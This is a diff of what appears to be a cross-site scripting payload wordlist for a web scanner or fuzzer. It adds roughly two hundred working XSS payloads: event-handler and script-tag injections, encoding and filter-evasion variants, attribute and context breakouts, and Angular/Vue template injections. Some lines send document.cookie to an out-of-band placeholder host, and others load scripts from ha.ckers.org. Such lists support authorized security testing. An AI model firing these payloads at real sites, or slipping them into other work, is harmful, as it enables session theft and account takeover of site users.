@@ -1,27 +1,222 @@
-<iframe/src="data:text/html,<svg onload=alert(1)>">
-<input type=image src onerror="prompt(1)">
+xss'"<>`zq
+'"><zq>
+"><zq>
+'><zq>
+<zq>
+</zq>
+&lt;zq&gt;
+%3Czq%3E
+%253Czq%253E
+\u003czq\u003e
+<script>alert(1)</script>
+<ScRiPt>alert(1)</sCrIpT>
+<script>alert(document.domain)</script>
+<script src=//{OAST}></script>
+<script>alert`1`</script>
+<img src=x onerror=alert(1)>
+<img src=x onerror=alert(document.domain)>
+<img/src/onerror=alert(1)>
+<svg onload=alert(1)>
+<svg/onload=alert(1)>
 <svg onload=alert(1)//
-<img src="/" =_=" title="onerror='prompt(1)'">
-<img src='1' onerror='alert(0)' <
-<script x> alert(1) </script 1=2
-<script x>alert('XSS')<script y>
-<svg/onload=location=`javas`+`cript:ale`+`rt%2`+`81%2`+`9`;//
 <svg////////onload=alert(1)>
 <svg id=x;onload=alert(1)>
 <svg id=`x`onload=alert(1)>
-<img src=1 alt=al lang=ert onerror=top[alt+lang](0)>
-<script>$=1,alert($)</script>
-<script ~~~>confirm(1)</script ~~~>
-<script>$=1,\u0061lert($)</script>
-<</script/script><script>eval('\\u'+'0061'+'lert(1)')//</script>
-<</script/script><script ~~~>\u0061lert(1)</script ~~~>
-</style></scRipt><scRipt>alert(1)</scRipt>
-<img src=x:prompt(eval(alt)) onerror=eval(src) alt=String.fromCharCode(88,83,83)>
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+<svg><set onbegin=alert(1) attributename=x>
+<svg><a><animate attributeName=href values=javascript:alert(1) /><text x=20 y=20>click</text></a>
+<svg><script>alert&#40;1&#41;</script>
 <svg><x><script>alert('1'&#41</x>
+<body onload=alert(1)>
+<body onpageshow=alert(1)>
+<details open ontoggle=alert(1)>
+<input autofocus onfocus=alert(1)>
+<input onblur=alert(1) autofocus><input autofocus>
+<input type=image src onerror="prompt(1)">
+<select autofocus onfocus=alert(1)>
+<textarea autofocus onfocus=alert(1)>
+<keygen autofocus onfocus=alert(1)>
+<video><source onerror=alert(1)>
+<video src=x onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+<iframe onload=alert(1)>
+<iframe src=javascript:alert(1)>
+<iframe srcdoc="<svg onload=alert(1)>">
+<iframe/src="data:text/html,<svg onload=alert(1)>">
 <iframe src=""/srcdoc='<svg onload=alert(1)>'>
-<svg><animate onbegin=alert() attributeName=x></svg>
+<object data=javascript:alert(1)>
+<embed src=javascript:alert(1)>
+<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>
+<marquee onstart=alert(1)>
+<style>@keyframes x{}</style><b style="animation-name:x" onanimationstart=alert(1)>
+<b style="transition:outline 1s" ontransitionend=alert(1) tabindex=1 id=x>
+<x onpointerover=alert(1)>hover
+<x contenteditable onfocus=alert(1) autofocus>
+<a id=x tabindex=1 onfocus=alert(1)></a>
+<a href=javascript:alert(1)>click</a>
+<a href="jav&#x09;ascript:alert(1)">click</a>
+<a href="&#106;avascript:alert(1)">click</a>
+<a href="javascript&colon;alert(1)">click</a>
+<form><button formaction=javascript:alert(1)>click
+<base href=//{OAST}/>
+<meta http-equiv=refresh content="0;url=javascript:alert(1)">
+<link rel=import href=//{OAST}>
+<img src=1 alt=al lang=ert onerror=top[alt+lang](1)>
+<img src=x:prompt(eval(alt)) onerror=eval(src) alt=String.fromCharCode(88,83,83)>
 <img/id="alert('XSS')\"/alt=\"/\"src=\"/\"onerror=eval(id)>
-<img src=1 onerror="s=document.createElement('script');s.src='http://xss.rocks/xss.js';document.body.appendChild(s);"
+<img src="/" =_=" title="onerror='prompt(1)'">
+<img src='1' onerror='alert(0)' <
+<img src=x onerror=alert&#40;1&#41;>
+<img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>
+<img src=x onerror=\u0061lert(1)>
+<img src=x onerror=eval(atob('YWxlcnQoMSk='))>
+<img src=x onerror=window['al'+'ert'](1)>
+<img src=x onerror=top['al'+'ert'](1)>
+<img src=x onerror=self[`alert`](1)>
+<img src=x onerror=(alert)(1)>
+<img src=x onerror=alert?.(1)>
+<img src=x onerror=throw/a/,Uncaught=1,g=alert,a=URL+0,onerror=eval,/1/g+a[12]+[1]+a[13]>
+<img src=x onerror=location='javascript:alert%281%29'>
+<img src=x onerror="alert(1)"//
+<img%0Asrc=x%0Aonerror=alert(1)>
+<img%09src=x%09onerror=alert(1)>
+<img%0Csrc=x%0Conerror=alert(1)>
+<img/src=x/onerror=alert(1)>
+<svg%0Aonload=alert(1)>
+<svg/onload=location=`javas`+`cript:ale`+`rt%2`+`81%2`+`9`;//
+<svg onload=setTimeout('alert\x281\x29')>
+<svg onload=Function`alert\x281\x29```>
+<svg onload=[1].find(alert)>
+<svg onload=alert.call(null,1)>
+<svg onload=onerror=alert;throw 1>
+<script>onerror=alert;throw 1</script>
+<script>{onerror=alert}throw 1</script>
+<script>throw onerror=alert,1</script>
+<script>$=1,alert($)</script>
+<script>$=1,\u0061lert($)</script>
+<script ~~~>confirm(1)</script ~~~>
+<script x>alert(1)</script 1=2
+<</script/script><script>eval('\\u'+'0061'+'lert(1)')//</script>
+<scr<script>ipt>alert(1)</scr</script>ipt>
+<scr<!---->ipt>alert(1)</script>
+<script/src=data:,alert(1)></script>
+<script src=data:text/javascript,alert(1)></script>
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+"><img src=x onerror=alert(1)>
+'><img src=x onerror=alert(1)>
+"><svg onload=alert(1)>
+</title><svg onload=alert(1)>
+</textarea><svg onload=alert(1)>
+</style><svg onload=alert(1)>
+</style></scRipt><scRipt>alert(1)</scRipt>
+</script><svg onload=alert(1)>
+</noscript><svg onload=alert(1)>
+</xmp><svg onload=alert(1)>
+</iframe><svg onload=alert(1)>
+</select><svg onload=alert(1)>
+--><svg onload=alert(1)>
+--!><svg onload=alert(1)>
+]]><svg onload=alert(1)>
+" autofocus onfocus=alert(1) x="
+' autofocus onfocus=alert(1) x='
+" onmouseover=alert(1) x="
+' onmouseover=alert(1) x='
+" onfocus=alert(1) autofocus="
+" onclick=alert(1)//
+x onmouseover=alert(1)
+x autofocus onfocus=alert(1)
+" accesskey=x onclick=alert(1) x="
+" style=animation-name:rotation onanimationstart=alert(1) x="
+"/onmouseover=alert(1)//
+"%20onfocus=alert(1)%20autofocus%20x="
+&quot; onmouseover=alert(1) x=&quot;
+javascript:alert(1)
+JaVaScRiPt:alert(1)
+javascript:alert(1)//
+javascript://%0aalert(1)
+javascript://comment%0Aalert(1)
+java%0ascript:alert(1)
+java%09script:alert(1)
+%09javascript:alert(1)
+&#x6A;avascript:alert(1)
+javascript&colon;alert(1)
+data:text/html,<script>alert(1)</script>
+data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
+vbscript:msgbox(1)
+'-alert(1)-'
+"-alert(1)-"
+';alert(1)//
+";alert(1)//
+\';alert(1)//
+\";alert(1)//
+'+alert(1)+'
+"+alert(1)+"
+'}alert(1);{'
+"}alert(1);{"
+'};alert(1);//
+${alert(1)}
+`-alert(1)-`
+</script><script>alert(1)</script>
+\u0027-alert(1)-\u0027
+\x27-alert(1)-\x27
+&apos;-alert(1)-&apos;
+&#39;-alert(1)-&#39;
+-alert(1)-
+1;alert(1)
+alert(1)
+{{constructor.constructor('alert(1)')()}}
+{{$on.constructor('alert(1)')()}}
+{{[].pop.constructor('alert(1)')()}}
+{{_openBlock.constructor('alert(1)')()}}
+[[constructor.constructor('alert(1)')()]]
+#{alert(1)}
+${7*7}
+{{7*7}}
+<x ng-app>{{constructor.constructor('alert(1)')()}}
+<div v-html="'<img src=x onerror=alert(1)>'">
+<input ng-focus=$event.view.alert(1) autofocus>
+<iframe srcdoc="&lt;img src=x onerror=alert(1)&gt;">
+<noscript><p title="</noscript><img src=x onerror=alert(1)>">
+<svg><style><img src=x onerror=alert(1)></style>
+<form><math><mtext></form><form><mglyph><style></math><img src onerror=alert(1)>
+<img src=x onerror=fetch('//{OAST}/?'+document.cookie)>
+<script>new Image().src='//{OAST}/?c='+document.cookie</script>
+"><script src=https://{OAST}></script>
+%3Cscript%3Ealert(1)%3C/script%3E
+%253Cscript%253Ealert(1)%253C%252Fscript%253E
+%3Csvg%20onload%3Dalert(1)%3E
+%22%3E%3Csvg%20onload%3Dalert(1)%3E
+&lt;script&gt;alert(1)&lt;/script&gt;
+&#60;script&#62;alert(1)&#60;/script&#62;
+\x3csvg onload=alert(1)\x3e
+\u003csvg onload=alert(1)\u003e
+%u003csvg onload=alert(1)%u003e
+%C0%BCscript%C0%BEalert(1)%C0%BC/script%C0%BE
+%EF%BC%9Csvg onload=alert(1)%EF%BC%9E
++ADw-script+AD4-alert(1)+ADw-/script+AD4-
+%00<svg onload=alert(1)>
+<svg onload=alert(1)%00>
+<a href="#" onclick="alert(1)">x</a>
+<a"/onclick=(confirm)()>click
+<a/href=javascript&colon;alert&lpar;1&rpar;>click
+<sVg OnLoAd=alert(1)>
+<svg onload=alert(1) x=">
+<svg onload=alert(1)<!--
+<img src=x onerror=alert(1) <!--
+<x onclick=alert(1)//x>
+<image src=x onerror=alert(1)>
+<svg><image href=x onerror=alert(1)>
+<svg><use href="data:image/svg+xml,<svg id='x' xmlns='http://www.w3.org/2000/svg'><image href='1' onerror='alert(1)'/></svg>#x"/>
+<xss id=x tabindex=1 onfocusin=alert(1)></xss>
+<xss onbeforescriptexecute=alert(1)><script>1</script>
+<xss popover id=x onbeforetoggle=alert(1)>x</xss><button popovertarget=x>c
+<xss oncontentvisibilityautostatechange=alert(1) style=display:block;content-visibility:auto>
+<dialog open onclose=alert(1)><form method=dialog><button>x
+<object data="data:text/html,<script>alert(1)</script>">
+<isindex type=image src=1 onerror=alert(1)>
+<table background=javascript:alert(1)>
+<frameset onload=alert(1)>
 '';!--"<XSS>=&{()}
 <SCRIPT SRC=http://ha.ckers.org/xss.js></SCRIPT>
 <IMG SRC="javascript:alert('XSS');">
@@ -42,59 +237,3 @@
 <INPUT TYPE="IMAGE" SRC="javascript:alert('XSS');">
 <BODY BACKGROUND="javascript:alert('XSS')">
 <BODY ONLOAD=alert('XSS')>
-<IMG DYNSRC="javascript:alert('XSS')">
-<IMG LOWSRC="javascript:alert('XSS')">
-<META HTTP-EQUIV="refresh" CONTENT="0;url=data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K">
-<BGSOUND SRC="javascript:alert('XSS');">
-<BR SIZE="&{alert('XSS')}">
-<LINK REL="stylesheet" HREF="javascript:alert('XSS');">
-<LINK REL="stylesheet" HREF="http://ha.ckers.org/xss.css">
-<STYLE>@import'http://ha.ckers.org/xss.css';</STYLE>
-<META HTTP-EQUIV="Link" Content="<http://ha.ckers.org/xss.css>; REL=stylesheet">
-<STYLE>BODY{-moz-binding:url("http://ha.ckers.org/xssmoz.xml#xss")}</STYLE>
-<IMG SRC='vbscript:msgbox("XSS")'>
-<IMG SRC="livescript:[code]">
-<META HTTP-EQUIV="refresh" CONTENT="0;url=javascript:alert('XSS');">
-<META HTTP-EQUIV="refresh" CONTENT="0; URL=http://;URL=javascript:alert('XSS');">
-<IFRAME SRC="javascript:alert('XSS');"></IFRAME>
-<FRAMESET><FRAME SRC="javascript:alert('XSS');"></FRAMESET>
-<TABLE BACKGROUND="javascript:alert('XSS')">
-<DIV STYLE="background-image: url(javascript:alert('XSS'))">
-<DIV STYLE="background-image: url(&#1;javascript:alert('XSS'))">
-<DIV STYLE="width: expression(alert('XSS'));">
-<STYLE>@im\port'\ja\vasc\ript:alert("XSS")';</STYLE>
-<IMG STYLE="xss:expr/*XSS*/ession(alert('XSS'))">
-<XSS STYLE="xss:expression(alert('XSS'))">
-<STYLE TYPE="text/javascript">alert('XSS');</STYLE>
-<STYLE>.XSS{background-image:url("javascript:alert('XSS')");}</STYLE><A CLASS=XSS></A>
-<STYLE type="text/css">BODY{background:url("javascript:alert('XSS')")}</STYLE>
-<BASE HREF="javascript:alert('XSS');//">
-<OBJECT TYPE="text/x-scriptlet" DATA="http://ha.ckers.org/scriptlet.html"></OBJECT>
-<a href="javascript&colon;\u0061&#x6C;&#101%72t&lpar;1&rpar;"><button>
-<div onmouseover='alert&lpar;1&rpar;'>DIV</div>
-<script>alert(1)</script>
-<iframe style="position:absolute;top:0;left:0;width:100%;height:100%" onmouseover="prompt(1)">
-<a href="jAvAsCrIpT&colon;alert&lpar;1&rpar;">X</a>
-<SCRIPT SRC="http://ha.ckers.org/xss.jpg"></SCRIPT>
-<a href=javascript&colon;alert&lpar;document&period;cookie&rpar;>Click Here</a>
-<%<!--'%><script>alert(1);</script -->
-<script src="data:text/javascript,alert(1)"></script>
-<HEAD><META HTTP-EQUIV="CONTENT-TYPE" CONTENT="text/html; charset=UTF-7"> </HEAD>+ADw-SCRIPT+AD4-alert('XSS');+ADw-/SCRIPT+AD4-
-<iframe/src \/\/onload = prompt(1)
-<SCRIPT a=">" SRC="http://ha.ckers.org/xss.js"></SCRIPT>
-<iframe/onreadystatechange=alert(1)
-<SCRIPT a=">" '' SRC="http://ha.ckers.org/xss.js"></SCRIPT>
-<svg/onload=alert(1)
-<SCRIPT "a='>'" SRC="http://ha.ckers.org/xss.js"></SCRIPT>
-<input value=<><iframe/src=javascript:confirm(1)
-<SCRIPT a=`>` SRC="http://ha.ckers.org/xss.js"></SCRIPT>
-<SCRIPT>document.write("<SCRI");</SCRIPT>PT SRC="http://ha.ckers.org/xss.js"></SCRIPT>
-http://www.<script>alert(1)</script .com
-<form><button formaction=javascript&colon;alert(1)>CLICKME
-<svg><script ?>alert(1)
-<img src=`xx:xx`onerror=alert(1)>
-<object type="text/x-scriptlet" data="http://jsfiddle.net/XLE63/ "></object>
-<math><a xlink:href="//jsfiddle.net/t846h/">click
-<svg contentScriptType=text/vbs><script>MsgBox+1
-<a href="data:text/html;base64_,<svg/onload=\u0061&#x6C;&#101%72t(1)>">X</a
-<iframe/onreadystatechange=\u0061\u006C\u0065\u0072\u0074('\u0061') worksinIE>
